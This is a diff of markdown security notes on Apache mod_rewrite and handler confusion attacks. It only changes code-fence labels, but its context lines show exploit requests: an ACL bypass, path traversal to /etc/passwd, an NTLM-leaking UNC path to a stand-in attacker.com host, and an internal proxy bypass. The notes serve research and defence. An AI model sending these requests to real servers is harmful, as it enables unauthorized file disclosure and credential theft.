@@ -60,7 +60,7 @@ RewriteRule "^/user/(.+)$" "/admin/$1"
 
 **Exploit:**
 
-```
+```http
 GET /user/orange%3Fadmin HTTP/1.1
 # RewriteRule matches, then %3F (?admin) truncates to /admin — ACL bypass
 ```
@@ -72,7 +72,7 @@ paths → traverse to serve source or invoke local gadgets.
 
 ### Primitive 2-1: Server-Side Source Code Disclosure
 
-```
+```http
 GET /view?page=../../../../etc/passwd HTTP/1.1
 # Via path traversal in RewriteRule backreference
 ```
@@ -114,7 +114,7 @@ AddHandler application/x-httpd-php .html
 
 **Windows UNC SSRF (CVE-2024-38472):**
 
-```
+```http
 GET /path HTTP/1.1
 # mod_rewrite sets r->filename = \\attacker.com\share\file
 # Windows follows UNC path, leaks NTLM credential or triggers SSRF
@@ -122,7 +122,7 @@ GET /path HTTP/1.1
 
 **Proxy encoding bypass (CVE-2024-39573, CVE-2024-38473):**
 
-```
+```http
 GET /proxy/http://internal-service/secret HTTP/1.1
 X-Forwarded-For: 127.0.0.1
 # Handler confusion causes proxy handler to invoke internal request
